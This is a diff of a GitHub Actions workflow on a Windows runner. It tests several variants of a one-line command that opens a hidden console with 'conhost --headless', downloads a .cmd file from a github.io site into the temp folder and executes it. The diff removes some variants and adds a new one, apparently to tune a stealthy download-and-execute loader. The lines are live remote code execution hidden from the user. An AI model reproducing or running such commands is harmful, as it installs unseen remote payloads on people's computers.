@@ -13,8 +13,8 @@ jobs:
     strategy:
       fail-fast: false
       matrix:
-        cand: [c1, c2, c3, c4, c5, c6]
-        rep: [1, 2]
+        cand: [c5, c6, c7]
+        rep: [1, 2, 3, 4]
     runs-on: windows-latest
     timeout-minutes: 12
     steps:
@@ -28,12 +28,9 @@ jobs:
           $ProgressPreference = 'SilentlyContinue'
           $site = 'https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/'
           switch ('${{ matrix.cand }}') {
-            'c1' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\photon.cmd""' }
-            'c2' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\pht.cmd""' }
-            'c3' { $run = 'conhost --headless cmd /c "curl -sL -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\photon.cmd""' }
-            'c4' { $run = 'cmd /c start "Photon Sniper" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\photon.cmd""' }
             'c5' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && "%TEMP%\photon.cmd""' }
             'c6' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" & call "%TEMP%\photon.cmd""' }
+            'c7' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" & "%TEMP%\photon.cmd""' }
           }
           Add-Type -TypeDefinition @"
           using System;
